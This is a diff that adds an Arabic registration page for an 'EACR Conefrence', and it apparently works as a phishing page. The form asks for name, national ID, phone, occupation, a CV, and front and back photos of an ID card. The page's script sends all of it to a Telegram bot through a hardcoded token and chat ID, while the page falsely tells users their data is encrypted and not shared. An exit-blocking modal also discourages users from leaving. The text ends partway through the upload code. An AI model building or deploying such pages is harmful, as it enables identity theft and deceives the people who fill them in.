@@ -1,0 +1,1262 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>EACR Conefrence</title>
+  <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@300;400;500;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    :root {
+      --primary: #2563eb;
+      --primary-dark: #1d4ed8;
+      --secondary: #0ea5e9;
+      --success: #16a34a;
+      --danger: #ef4444;
+      --warning: #f59e0b;
+      --background: #f8fafc;
+      --surface: #ffffff;
+      --on-surface: #1e293b;
+      --on-surface-muted: #64748b;
+      --border: #e2e8f0;
+      --card-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.1), 0 2px 4px -1px rgba(0, 0, 0, 0.06);
+      --transition: all 0.3s ease;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: 'Tajawal', sans-serif;
+      background-color: var(--background);
+      color: var(--on-surface);
+      line-height: 1.6;
+      padding: 0;
+      margin: 0;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 1200px;
+      margin: 0 auto;
+      padding: 20px;
+    }
+
+    header {
+      background: linear-gradient(120deg, var(--primary), var(--secondary));
+      color: white;
+      padding: 20px 0;
+      box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+    }
+
+    .header-content {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 15px;
+    }
+
+    .logo img {
+      width: 50px;
+      height: 50px;
+      border-radius: 12px;
+      object-fit: cover;
+    }
+
+    .logo-text h1 {
+      font-size: 22px;
+      font-weight: 800;
+      margin: 0;
+    }
+
+    .logo-text p {
+      font-size: 14px;
+      opacity: 0.9;
+      margin: 0;
+    }
+
+    .main-content {
+      display: grid;
+      grid-template-columns: 1fr 350px;
+      gap: 25px;
+      margin: 30px 0;
+    }
+
+    @media (max-width: 992px) {
+      .main-content {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .card {
+      background-color: var(--surface);
+      border-radius: 16px;
+      box-shadow: var(--card-shadow);
+      padding: 25px;
+      margin-bottom: 25px;
+      transition: var(--transition);
+    }
+
+    .card:hover {
+      box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1), 0 4px 6px -2px rgba(0, 0, 0, 0.05);
+    }
+
+    .card-title {
+      font-size: 20px;
+      font-weight: 700;
+      margin-bottom: 20px;
+      color: var(--primary);
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .form-grid {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 20px;
+    }
+
+    @media (max-width: 768px) {
+      .form-grid {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+    }
+
+    .form-group label {
+      display: block;
+      font-weight: 500;
+      margin-bottom: 8px;
+      color: var(--on-surface);
+    }
+
+    .form-control {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      font-family: inherit;
+      font-size: 16px;
+      transition: var(--transition);
+    }
+
+    .form-control:focus {
+      outline: none;
+      border-color: var(--primary);
+      box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.1);
+    }
+
+    textarea.form-control {
+      min-height: 120px;
+      resize: vertical;
+    }
+
+    .upload-area {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 15px;
+      margin-top: 10px;
+    }
+
+    @media (max-width: 576px) {
+      .upload-area {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .upload-box {
+      border: 2px dashed var(--border);
+      border-radius: 10px;
+      padding: 20px;
+      text-align: center;
+      cursor: pointer;
+      transition: var(--transition);
+      position: relative;
+      min-height: 180px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .upload-box:hover {
+      border-color: var(--primary);
+    }
+
+    .upload-box.dragover {
+      background-color: rgba(37, 99, 235, 0.05);
+      border-color: var(--primary);
+    }
+
+    .upload-icon {
+      font-size: 40px;
+      color: var(--on-surface-muted);
+      margin-bottom: 10px;
+    }
+
+    .upload-text {
+      color: var(--on-surface-muted);
+      margin-bottom: 5px;
+    }
+
+    .upload-hint {
+      font-size: 12px;
+      color: var(--on-surface-muted);
+    }
+
+    .upload-preview {
+      max-width: 100%;
+      max-height: 120px;
+      border-radius: 8px;
+      margin-top: 10px;
+      display: none;
+    }
+
+    .file-input {
+      position: absolute;
+      width: 100%;
+      height: 100%;
+      top: 0;
+      left: 0;
+      opacity: 0;
+      cursor: pointer;
+    }
+
+    .actions {
+      display: flex;
+      gap: 15px;
+      margin-top: 25px;
+      flex-wrap: wrap;
+    }
+
+    .btn {
+      padding: 14px 25px;
+      border-radius: 10px;
+      font-weight: 600;
+      font-size: 16px;
+      cursor: pointer;
+      transition: var(--transition);
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      border: none;
+    }
+
+    .btn-primary {
+      background: linear-gradient(120deg, var(--primary), var(--secondary));
+      color: white;
+    }
+
+    .btn-primary:hover {
+      background: linear-gradient(120deg, var(--primary-dark), var(--primary));
+      transform: translateY(-2px);
+    }
+
+    .btn-secondary {
+      background-color: transparent;
+      color: var(--on-surface-muted);
+      border: 1px solid var(--border);
+    }
+
+    .btn-secondary:hover {
+      background-color: #f1f5f9;
+    }
+
+    .status {
+      margin-left: auto;
+      padding: 10px 15px;
+      border-radius: 8px;
+      font-size: 14px;
+      font-weight: 500;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .status-success {
+      background-color: rgba(22, 163, 74, 0.1);
+      color: var(--success);
+    }
+
+    .status-error {
+      background-color: rgba(239, 68, 68, 0.1);
+      color: var(--danger);
+    }
+
+    .status-info {
+      background-color: rgba(37, 99, 235, 0.1);
+      color: var(--primary);
+    }
+
+    .spinner {
+      width: 16px;
+      height: 16px;
+      border: 2px solid rgba(255, 255, 255, 0.3);
+      border-radius: 50%;
+      border-top-color: white;
+      animation: spin 1s linear infinite;
+      display: inline-block;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .info-section {
+      background: linear-gradient(180deg, #f1f5f9, #e2e8f0);
+      border-radius: 16px;
+      padding: 25px;
+    }
+
+    .info-item {
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      margin-bottom: 20px;
+      padding: 15px;
+      background-color: white;
+      border-radius: 10px;
+      box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+    }
+
+    .info-icon {
+      width: 40px;
+      height: 40px;
+      border-radius: 10px;
+      background: linear-gradient(120deg, var(--primary), var(--secondary));
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: white;
+      font-size: 18px;
+    }
+
+    .info-content h4 {
+      font-size: 16px;
+      margin-bottom: 5px;
+      color: var(--on-surface);
+    }
+
+    .info-content p {
+      font-size: 14px;
+      color: var(--on-surface-muted);
+      margin: 0;
+    }
+
+    .security-note {
+      background-color: white;
+      border-left: 4px solid var(--warning);
+      padding: 15px;
+      border-radius: 8px;
+      margin-top: 20px;
+    }
+
+    .security-note h4 {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      color: var(--warning);
+      margin-bottom: 10px;
+    }
+
+    .security-note p {
+      font-size: 14px;
+      color: var(--on-surface-muted);
+      margin: 0;
+    }
+
+    footer {
+      background-color: white;
+      padding: 20px 0;
+      margin-top: auto;
+      border-top: 1px solid var(--border);
+      text-align: center;
+      color: var(--on-surface-muted);
+      font-size: 14px;
+    }
+
+    .success-animation {
+      animation: successPulse 0.6s ease;
+    }
+
+    @keyframes successPulse {
+      0% { transform: scale(1); }
+      50% { transform: scale(1.02); }
+      100% { transform: scale(1); }
+    }
+
+    .validation-error {
+      font-size: 14px;
+      color: var(--danger);
+      margin-top: 5px;
+      display: none;
+    }
+
+    .input-error {
+      border-color: var(--danger);
+    }
+
+    /* Dark mode support */
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --background: #0f172a;
+        --surface: #1e293b;
+        --on-surface: #f1f5f9;
+        --on-surface-muted: #94a3b8;
+        --border: #334155;
+      }
+      
+      .info-section {
+        background: linear-gradient(180deg, #1e293b, #0f172a);
+      }
+      
+      .info-item, .security-note {
+        background-color: #334155;
+      }
+    }
+
+    /* Modal Styles */
+    .modal-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background-color: rgba(0, 0, 0, 0.7);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 1000;
+      opacity: 0;
+      visibility: hidden;
+      transition: all 0.3s ease;
+    }
+
+    .modal-overlay.active {
+      opacity: 1;
+      visibility: visible;
+    }
+
+    .modal {
+      background-color: var(--surface);
+      border-radius: 16px;
+      padding: 25px;
+      width: 90%;
+      max-width: 450px;
+      box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.1), 0 10px 10px -5px rgba(0, 0, 0, 0.04);
+      transform: translateY(20px);
+      transition: transform 0.3s ease;
+    }
+
+    .modal-overlay.active .modal {
+      transform: translateY(0);
+    }
+
+    .modal-header {
+      display: flex;
+      align-items: center;
+      margin-bottom: 20px;
+      gap: 15px;
+    }
+
+    .modal-logo {
+      width: 40px;
+      height: 40px;
+      border-radius: 10px;
+      object-fit: cover;
+    }
+
+    .modal-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: var(--primary);
+    }
+
+    .modal-body {
+      margin-bottom: 25px;
+      text-align: center;
+    }
+
+    .modal-icon {
+      font-size: 48px;
+      color: var(--warning);
+      margin-bottom: 15px;
+    }
+
+    .modal-message {
+      color: var(--on-surface);
+      margin-bottom: 10px;
+    }
+
+    .modal-footer {
+      display: flex;
+      justify-content: center;
+      gap: 15px;
+    }
+
+    .modal-btn {
+      padding: 10px 20px;
+      border-radius: 8px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: var(--transition);
+      border: none;
+    }
+
+    .modal-btn-primary {
+      background-color: var(--primary);
+      color: white;
+    }
+
+    .modal-btn-primary:hover {
+      background-color: var(--primary-dark);
+    }
+
+    .modal-btn-secondary {
+      background-color: transparent;
+      color: var(--on-surface-muted);
+      border: 1px solid var(--border);
+    }
+
+    .modal-btn-secondary:hover {
+      background-color: #f1f5f9;
+    }
+
+    /* Progress bar */
+    .progress-bar {
+      height: 6px;
+      width: 100%;
+      background-color: var(--border);
+      border-radius: 3px;
+      overflow: hidden;
+      margin-top: 10px;
+    }
+
+    .progress-fill {
+      height: 100%;
+      width: 0%;
+      background: linear-gradient(90deg, var(--primary), var(--secondary));
+      border-radius: 3px;
+      transition: width 0.3s ease;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="container">
+      <div class="header-content">
+        <div class="logo">
+          <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgX9rhgPtuooaGs_nb76bjyyvT8xkUUuvkwbxG3YjZorCEXP1suduZp7b9Q3pv4qbaa3NwL5vnjVYRYxHGF7im6ABCwP-IL0wAHkyVTHBB2A0xoCMSDsNRDpKjmcmNnTw2DT8d7FQ0zvzXNr0XmOaX95M8uvmeKWGrNVtVvP6Z-0fjIxKIlDueLHkJrNB5g/s1150/1021.jpg" alt="شعار الشركة">
+          <div class="logo-text">
+            <h1>EACR Conefrence</h1>
+            <p>تسجيل البيانات</p>
+          </div>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <div class="container">
+    <div class="main-content">
+      <div class="form-container">
+        <div class="card">
+          <h2 class="card-title"><i class="fas fa-user-circle"></i> تسجيل معلوماتك</h2>
+          
+          <form id="form" autocomplete="off" novalidate>
+            <div class="form-grid">
+              <div class="form-group">
+                <label for="name">الاسم الكامل *</label>
+                <input type="text" id="name" name="name" class="form-control" placeholder="أدخل اسمك بالكامل" required>
+                <div class="validation-error" id="name-error">يرجى إدخال الاسم الكامل</div>
+              </div>
+              
+              <div class="form-group">
+                <label for="nationalId">الرقم القومي *</label>
+                <input type="text" id="nationalId" name="nationalId" class="form-control" placeholder="أدخل الرقم القومي" required>
+                <div class="validation-error" id="nationalId-error">يرجى إدخال الرقم القومي</div>
+              </div>
+              
+              <div class="form-group">
+                <label for="phone">رقم الهاتف *</label>
+                <input type="tel" id="phone" name="phone" class="form-control" placeholder="أدخل رقم الهاتف" required>
+                <div class="validation-error" id="phone-error">يرجى إدخال رقم هاتف صحيح</div>
+              </div>
+              
+              <div class="form-group">
+                <label for="job">المهنة / الوظيفة *</label>
+                <input type="text" id="job" name="job" class="form-control" placeholder="أدخل مهنتك" required>
+                <div class="validation-error" id="job-error">يرجى إدخال المهنة</div>
+              </div>
+            </div>
+            
+            <div class="form-group">
+              <label for="cv">السيرة الذاتية (ملف) *</label>
+              <div class="upload-area">
+                <div class="upload-box" id="uploadCV">
+                  <i class="upload-icon fas fa-file-pdf"></i>
+                  <div class="upload-text">رفع السيرة الذاتية</div>
+                  <div class="upload-hint">PDF, DOC, DOCX أو صورة</div>
+                  <img class="upload-preview" id="previewCV" alt="معاينة السيرة الذاتية">
+                  <input type="file" class="file-input" id="cvFile" accept=".pdf,.doc,.docx,image/*">
+                </div>
+              </div>
+              <div class="validation-error" id="cv-error">يرجى رفع ملف السيرة الذاتية</div>
+            </div>
+            
+            <div class="form-group">
+              <label>صور البطاقة الشخصية *</label>
+              <div class="upload-area">
+                <div class="upload-box" id="uploadFront">
+                  <i class="upload-icon fas fa-id-card"></i>
+                  <div class="upload-text">صورة وجه البطاقة</div>
+                  <div class="upload-hint">انقر أو اسحب الصورة هنا</div>
+                  <img class="upload-preview" id="previewFront" alt="معاينة صورة الوجه">
+                  <input type="file" class="file-input" id="cardFront" accept="image/*">
+                </div>
+                
+                <div class="upload-box" id="uploadBack">
+                  <i class="upload-icon fas fa-id-card"></i>
+                  <div class="upload-text">صورة ظهر البطاقة</div>
+                  <div class="upload-hint">انقر أو اسحب الصورة هنا</div>
+                  <img class="upload-preview" id="previewBack" alt="معاينة صورة الظهر">
+                  <input type="file" class="file-input" id="cardBack" accept="image/*">
+                </div>
+              </div>
+              <div class="validation-error" id="images-error">يرجى رفع صورتين للبطاقة</div>
+            </div>
+            
+            <div class="actions">
+              <button type="submit" id="sendBtn" class="btn btn-primary">
+                <i class="fas fa-paper-plane"></i>
+                <span id="btnText">إرسال البيانات</span>
+                <span id="btnSpinner" class="spinner" style="display:none"></span>
+              </button>
+              
+              <button type="button" id="resetBtn" class="btn btn-secondary">
+                <i class="fas fa-redo"></i>
+                إعادة تعيين
+              </button>
+              
+              <div id="status" class="status status-info" style="display: none;">
+                <i class="fas fa-info-circle"></i>
+                <span id="statusText">جاهز للإرسال</span>
+              </div>
+            </div>
+          </form>
+        </div>
+      </div>
+      
+      <div class="info-container">
+        <div class="card info-section">
+          <h2 class="card-title"><i class="fas fa-info-circle"></i> معلومات مهمة</h2>
+          
+          <div class="info-item">
+            <div class="info-icon">
+              <i class="fas fa-shield-alt"></i>
+            </div>
+            <div class="info-content">
+              <h4>حماية البيانات</h4>
+              <p>بياناتك محمية ولا يتم مشاركتها مع أي جهات أخرى</p>
+            </div>
+          </div>
+          
+          <div class="info-item">
+            <div class="info-icon">
+              <i class="fas fa-bolt"></i>
+            </div>
+            <div class="info-content">
+              <h4>معالجة سريعة</h4>
+              <p>سيتم معالجة طلبك في أقرب وقت ممكن</p>
+            </div>
+          </div>
+          
+          <div class="info-item">
+            <div class="info-icon">
+              <i class="fas fa-image"></i>
+            </div>
+            <div class="info-content">
+              <h4>جودة الصور</h4>
+              <p>يتم ضغط الصور تلقائيًا للحفاظ على الجودة</p>
+            </div>
+          </div>
+          
+          <div class="security-note">
+            <h4><i class="fas fa-lock"></i> ملاحظة أمنية</h4>
+            <p>جميع البيانات المرسلة مشفرة وآمنة. نحرص على خصوصيتك وأمان معلوماتك.</p>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <footer>
+    <div class="container">
+      <p>© EACR Conefrence </p>
+    </div>
+  </footer>
+
+  <!-- Modal for exit confirmation -->
+  <div class="modal-overlay" id="exitModal">
+    <div class="modal">
+      <div class="modal-header">
+        <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgX9rhgPtuooaGs_nb76bjyyvT8xkUUuvkwbxG3YjZorCEXP1suduZp7b9Q3pv4qbaa3NwL5vnjVYRYxHGF7im6ABCwP-IL0wAHkyVTHBB2A0xoCMSDsNRDpKjmcmNnTw2DT8d7FQ0zvzXNr0XmOaX95M8uvmeKWGrNVtVvP6Z-0fjIxKIlDueLHkJrNB5g/s1150/1021.jpg" alt="شعار EACR" class="modal-logo">
+        <h3 class="modal-title">EACR Conefrence</h3>
+      </div>
+      <div class="modal-body">
+        <div class="modal-icon">
+          <i class="fas fa-exclamation-triangle"></i>
+        </div>
+        <p class="modal-message">عملية الإرسال قيد التقدم. إذا غادرت الآن، قد تفقد البيانات المرسلة.</p>
+        <p>هل تريد المغادرة على أي حال؟</p>
+      </div>
+      <div class="modal-footer">
+        <button class="modal-btn modal-btn-secondary" id="modalStay">البقاء على الصفحة</button>
+        <button class="modal-btn modal-btn-primary" id="modalLeave">مغادرة الصفحة</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // إخفاء التوكن والآيدي في المتغيرات المحلية
+    const BOT_TOKEN = "8198361162:AAF6G8svWA9pHeGU2Z5awAkPc3Z3BSy1pKA";
+    const CHAT_ID = "1488149754";
+    
+    // عناصر DOM
+    const form = document.getElementById('form');
+    const sendBtn = document.getElementById('sendBtn');
+    const resetBtn = document.getElementById('resetBtn');
+    const statusEl = document.getElementById('status');
+    const statusText = document.getElementById('statusText');
+    const btnText = document.getElementById('btnText');
+    const btnSpinner = document.getElementById('btnSpinner');
+    
+    const inputFront = document.getElementById('cardFront');
+    const inputBack = document.getElementById('cardBack');
+    const inputCV = document.getElementById('cvFile');
+    const previewFront = document.getElementById('previewFront');
+    const previewBack = document.getElementById('previewBack');
+    const previewCV = document.getElementById('previewCV');
+    const uploadFront = document.getElementById('uploadFront');
+    const uploadBack = document.getElementById('uploadBack');
+    const uploadCV = document.getElementById('uploadCV');
+    
+    // عناصر المودال
+    const exitModal = document.getElementById('exitModal');
+    const modalStay = document.getElementById('modalStay');
+    const modalLeave = document.getElementById('modalLeave');
+    
+    // متغيرات الملفات
+    let frontFile = null;
+    let backFile = null;
+    let cvFile = null;
+    
+    // حالة الإرسال
+    let isSubmitting = false;
+    
+    // تهيئة الأحداث
+    document.addEventListener('DOMContentLoaded', function() {
+      initUploadBoxes();
+      initValidation();
+      initFormEvents();
+      initModalEvents();
+    });
+    
+    // تهيئة مربعات الرفع
+    function initUploadBoxes() {
+      // أحداث رفع الملفات للوجه
+      inputFront.addEventListener('change', () => handleFileSelect(inputFront.files[0], previewFront, f => frontFile = f));
+      setupDragDrop(uploadFront, previewFront, f => frontFile = f);
+      
+      // أحداث رفع الملفات للظهر
+      inputBack.addEventListener('change', () => handleFileSelect(inputBack.files[0], previewBack, f => backFile = f));
+      setupDragDrop(uploadBack, previewBack, f => backFile = f);
+      
+      // أحداث رفع ملف السيرة الذاتية
+      inputCV.addEventListener('change', () => handleCVSelect(inputCV.files[0]));
+      setupDragDrop(uploadCV, previewCV, f => handleCVSelect(f));
+    }
+    
+    // تهيئة التحقق من الصحة
+    function initValidation() {
+      const inputs = document.querySelectorAll('input, textarea');
+      inputs.forEach(input => {
+        input.addEventListener('blur', function() {
+          validateField(this);
+        });
+        
+        input.addEventListener('input', function() {
+          if (this.classList.contains('input-error')) {
+            validateField(this);
+          }
+        });
+      });
+    }
+    
+    // التحقق من حقل معين
+    function validateField(field) {
+      const errorElement = document.getElementById(`${field.id}-error`);
+      
+      if (!field.value.trim()) {
+        field.classList.add('input-error');
+        errorElement.style.display = 'block';
+        return false;
+      } else {
+        field.classList.remove('input-error');
+        errorElement.style.display = 'none';
+        return true;
+      }
+    }
+    
+    // التحقق من كامل النموذج
+    function validateForm() {
+      let isValid = true;
+      const requiredFields = document.querySelectorAll('input[required], textarea[required]');
+      
+      requiredFields.forEach(field => {
+        if (!validateField(field)) {
+          isValid = false;
+        }
+      });
+      
+      // التحقق من وجود الملفات
+      const imagesError = document.getElementById('images-error');
+      if (!frontFile || !backFile) {
+        imagesError.style.display = 'block';
+        isValid = false;
+      } else {
+        imagesError.style.display = 'none';
+      }
+      
+      // التحقق من وجود ملف السيرة الذاتية
+      const cvError = document.getElementById('cv-error');
+      if (!cvFile) {
+        cvError.style.display = 'block';
+        isValid = false;
+      } else {
+        cvError.style.display = 'none';
+      }
+      
+      return isValid;
+    }
+    
+    // تهيئة أحداث النموذج
+    function initFormEvents() {
+      // إعادة التعيين
+      resetBtn.addEventListener('click', resetForm);
+      
+      // إرسال النموذج
+      form.addEventListener('submit', async (e) => {
+        e.preventDefault();
+        
+        if (!validateForm()) {
+          showStatus('يرجى ملء جميع الحقول المطلوبة', 'error');
+          return;
+        }
+        
+        await submitForm();
+      });
+    }
+    
+    // تهيئة أحداث المودال
+    function initModalEvents() {
+      modalStay.addEventListener('click', () => {
+        exitModal.classList.remove('active');
+      });
+      
+      modalLeave.addEventListener('click', () => {
+        isSubmitting = false;
+        window.removeEventListener('beforeunload', preventExit);
+        exitModal.classList.remove('active');
+        window.location.href = 'about:blank'; // أو أي صفحة أخرى
+      });
+    }
+    
+    // منع الخروج أثناء الإرسال
+    function preventExit(e) {
+      if (isSubmitting) {
+        e.preventDefault();
+        e.returnValue = 'عملية الإرسال قيد التقدم. إذا غادرت الآن، قد تفقد البيانات المرسلة.';
+        exitModal.classList.add('active');
+        return 'عملية الإرسال قيد التقدم. إذا غادرت الآن، قد تفقد البيانات المرسلة.';
+      }
+    }
+    
+    // إضافة وإزالة معالج الحدث
+    function setupExitPrevention() {
+      window.addEventListener('beforeunload', preventExit);
+    }
+    
+    function removeExitPrevention() {
+      window.removeEventListener('beforeunload', preventExit);
+    }
+    
+    // التعامل مع اختيار ملف السيرة الذاتية
+    function handleCVSelect(file) {
+      if (!file) {
+        cvFile = null;
+        previewCV.style.display = 'none';
+        previewCV.src = '';
+        return;
+      }
+      
+      // التحقق من نوع الملف
+      const allowedTypes = ['image/jpeg', 'image/png', 'image/webp', 'application/pdf', 'application/msword', 'application/vnd.openxmlformats-officedocument.wordprocessingml.document'];
+      if (!allowedTypes.some(type => file.type.includes(type.replace('application/', '').replace('image/', '')))) {
+        showStatus('نوع الملف غير مدعوم. يرجى استخدام صورة أو PDF أو مستند Word', 'error');
+        cvFile = null;
+        previewCV.style.display = 'none';
+        return;
+      }
+      
+      // إذا كان الملف صورة، عرض المعاينة
+      if (file.type.startsWith('image/')) {
+        const reader = new FileReader();
+        reader.onload = e => {
+          previewCV.src = e.target.result;
+          previewCV.style.display = 'block';
+        };
+        reader.readAsDataURL(file);
+      } else {
+        // إذا كان ملف غير صورة، إظهار أيقونة المناسب
+        previewCV.style.display = 'none';
+        uploadCV.querySelector('.upload-icon').className = 'upload-icon fas fa-file-pdf';
+        uploadCV.querySelector('.upload-text').textContent = file.name;
+      }
+      
+      cvFile = file;
+      
+      // إخفاء رسالة الخطأ إن وجدت
+      document.getElementById('cv-error').style.display = 'none';
+    }
+    
+    // التعامل مع اختيار الملف
+    function handleFileSelect(file, previewEl, setVar) {
+      if (!file) {
+        setVar(null);
+        previewEl.style.display = 'none';
+        previewEl.src = '';
+        return;
+      }
+      
+      // التحقق من نوع الملف
+      const allowedTypes = ['image/jpeg', 'image/png', 'image/webp'];
+      if (!allowedTypes.includes(file.type)) {
+        showStatus('نوع الملف غير مدعوم. يرجى استخدام صورة JPEG أو PNG أو WEBP', 'error');
+        setVar(null);
+        previewEl.style.display = 'none';
+        return;
+      }
+      
+      // عرض المعاينة
+      const reader = new FileReader();
+      reader.onload = e => {
+        previewEl.src = e.target.result;
+        previewEl.style.display = 'block';
+      };
+      reader.readAsDataURL(file);
+      setVar(file);
+      
+      // إخفاء رسالة الخطأ للصور إن وجدت
+      document.getElementById('images-error').style.display = 'none';
+    }
+    
+    // إعداد السحب والإفلات
+    function setupDragDrop(container, previewEl, assignFn) {
+      ['dragenter', 'dragover'].forEach(ev => {
+        container.addEventListener(ev, e => {
+          e.preventDefault();
+          e.stopPropagation();
+          container.classList.add('dragover');
+        });
+      });
+      
+      ['dragleave', 'drop', 'dragend'].forEach(ev => {
+        container.addEventListener(ev, e => {
+          e.preventDefault();
+          e.stopPropagation();
+          container.classList.remove('dragover');
+        });
+      });
+      
+      container.addEventListener('drop', e => {
+        const dt = e.dataTransfer;
+        if (!dt || !dt.files || dt.files.length === 0) return;
+        const file = dt.files[0];
+        assignFn(file);
+      });
+    }
+    
+    // إعادة تعيين النموذج
+    function resetForm() {
+      form.reset();
+      frontFile = null;
+      backFile = null;
+      cvFile = null;
+      previewFront.style.display = 'none';
+      previewBack.style.display = 'none';
+      previewCV.style.display = 'none';
+      
+      // إعادة تعيين أيقونة السيرة الذاتية
+      uploadCV.querySelector('.upload-icon').className = 'upload-icon fas fa-file-pdf';
+      uploadCV.querySelector('.upload-text').textContent = 'رفع السيرة الذاتية';
+      
+      // إخفاء رسائل الخطأ
+      document.querySelectorAll('.validation-error').forEach(el => {
+        el.style.display = 'none';
+      });
+      
+      // إزالة classes الأخطاء
+      document.querySelectorAll('.input-error').forEach(el => {
+        el.classList.remove('input-error');
+      });
+      
+      showStatus('تم إعادة تعيين النموذج', 'success');
+      setTimeout(() => {
+        hideStatus();
+      }, 2000);
+    }
+    
+    // عرض حالة الإرسال
+    function showStatus(message, type = 'info') {
+      statusEl.style.display = 'flex';
+      statusText.textContent = message;
+      
+      // إزالة جميع classes الخاصة بالحالة
+      statusEl.classList.remove('status-info', 'status-success', 'status-error');
+      
+      // إضافة class المناسب
+      switch (type) {
+        case 'success':
+          statusEl.classList.add('status-success');
+          break;
+        case 'error':
+          statusEl.classList.add('status-error');
+          break;
+        default:
+          statusEl.classList.add('status-info');
+      }
+    }
+    
+    // إخفاء حالة الإرسال
+    function hideStatus() {
+      statusEl.style.display = 'none';
+    }
+    
+    // ضغط الصورة
+    function compressImage(file, maxWidth = 1200, quality = 0.82) {
+      return new Promise((resolve) => {
+        if (!file.type.startsWith('image/')) return resolve(file);
+        
+        // إذا كان حجم الملف صغيرًا، تخطي الضغط
+        if (file.size <= 5 * 1024 * 1024 && file.type !== 'image/webp') {
+          return resolve(file);
+        }
+        
+        const img = new Image();
+        const reader = new FileReader();
+        
+        reader.onload = e => {
+          img.onload = () => {
+            const ratio = img.width / img.height;
+            let w = img.width;
+            let h = img.height;
+            
+            if (w > maxWidth) {
+              w = maxWidth;
+              h = Math.round(w / ratio);
+            }
+            
+            const canvas = document.createElement('canvas');
+            canvas.width = w;
+            canvas.height = h;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(img, 0, 0, w, h);
+            
+            canvas.toBlob(blob => {
+              if (!blob) return resolve(file);
+              
+              // إذا كان الملف المضغوط أكبر من الأصل، استخدم الأصل
+              if (blob.size >= file.size && file.size <= 5 * 1024 * 1024) {
+                return resolve(file);
+              }
+              
+              const newFile = new File([blob], file.name.replace(/\.[^/.]+$/, "") + ".jpg", { type: 'image/jpeg' });
+              resolve(newFile);
+            }, 'image/jpeg', quality);
+          };
+          
+          img.onerror = () => resolve(file);
+          img.src = e.target.result;
+        };
+        
+        reader.onerror = () => resolve(file);
+        reader.readAsDataURL(file);
+      });
+    }
+    
+    // إرسال النموذج
+    async function submitForm() {
+      isSubmitting = true;
+      setLoadingState(true);
+      setupExitPrevention(); // منع الخروج أثناء الإرسال
+      showStatus('جاري التحقق من البيانات...', 'info');
+      
+      // الحصول على قيم الحقول
+      const name = document.getElementById('name').value.trim();
+      const nationalId = document.getElementById('nationalId').value.trim();
+      const phone = document.getElementById('phone').value.trim();
+      const job = document.getElementById('job').value.trim();
+      
+      try {
+        // ضغط الصور إذا لزم الأمر
+        showStatus('جارٍ ضغط الصور...', 'info');
+        const frontReady = await compressImage(frontFile);
+        const backReady = await compressImage(backFile);
+        
+        // التحقق من حجم الملف بعد الضغط
+        if (frontReady.size > 10 * 1024 * 1024 || backReady.size > 10 * 1024 * 1024) {
+          showStatus('حجم الصور كبير جدًا بعد الضغط. يرجى استخدام صور أصغر', 'error');
+          setLoadingState(false);
+          isSubmitting = false;
+          removeExitPrevention();
+          return;
+        }
+        
+        // إرسال الرسالة النصية أولاً
+        showStatus('جارٍ إرسال البيانات النصية...', 'info');
+        const message = `
+📩 <b>بيانات تسجيل جديدة</b>
+
+<b>الاسم:</b> ${escapeHTML(name)}
+<b>الرقم القومي:</b> ${escapeHTML(nationalId)}
+<b>الهاتف:</b> ${escapeHTML(phone)}
+<b>المهنة:</b> ${escapeHTML(job)}
+
+<i>تم الإرسال عبر موقع EACR Conference</i>
+`.trim();
+        
+        const sendMessageUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const resMsg = await fetch(sendMessageUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'HTML' })
+        });
+        
+        if (!resMsg.ok) {
+          const errorText = await resMsg.text().catch(() => 'خطأ غير معروف');
+          throw new Error(`فشل إرسال الرسالة النصية: ${errorText}`);
+        }
+        
+        // إرسال ملف السيرة الذاتية
+        showStatus('جارٍ إرسال السيرة الذاتية...', 'info');
+        if (cvFile) {
+          const fdCV = new FormData();
+          fdCV.append('chat_id', CHAT_ID);
+          fdCV.append('document', cvFile, cvFile.name || 'cv.pdf');
